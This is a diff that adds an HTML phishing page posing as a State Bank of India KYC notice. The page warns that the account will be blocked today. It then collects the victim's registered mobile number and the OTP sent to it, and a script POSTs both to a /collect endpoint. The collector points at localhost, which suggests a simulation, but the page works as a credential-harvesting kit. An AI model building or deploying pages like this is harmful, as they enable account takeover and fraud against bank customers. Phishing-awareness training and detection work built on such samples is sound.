@@ -1,0 +1,41 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>SBI KYC Update - Account Blocked</title>
+<style>body{font-family:sans-serif;margin:16px}input,button{display:block;width:100%;margin:8px 0;padding:10px}</style>
+</head>
+<body>
+<h2>State Bank of India: KYC update required</h2>
+<p>Your account will be blocked today. Complete your KYC to continue using net banking.</p>
+<form id="step1">
+  <label for="mobile">Registered mobile number</label>
+  <input id="mobile" name="mobile" type="tel" placeholder="Mobile number">
+  <button type="submit">Continue</button>
+</form>
+<form id="step2" style="display:none">
+  <label for="otp">Enter the OTP sent to your mobile</label>
+  <input id="otp" name="otp" inputmode="numeric" placeholder="OTP">
+  <button type="submit">Verify</button>
+</form>
+<p id="done" style="display:none">Thank you. Your KYC is being updated.</p>
+<script>
+  const collect = (data) => fetch(`http://localhost:${location.port}/collect`, {
+    method: "POST", headers: {"Content-Type": "application/x-www-form-urlencoded"},
+    body: new URLSearchParams(data).toString()});
+  document.getElementById("step1").addEventListener("submit", (e) => {
+    e.preventDefault();
+    collect({mobile: document.getElementById("mobile").value});
+    document.getElementById("step1").style.display = "none";
+    document.getElementById("step2").style.display = "block";
+  });
+  document.getElementById("step2").addEventListener("submit", (e) => {
+    e.preventDefault();
+    collect({otp: document.getElementById("otp").value});
+    document.getElementById("step2").style.display = "none";
+    document.getElementById("done").style.display = "block";
+  });
+</script>
+</body>
+</html>
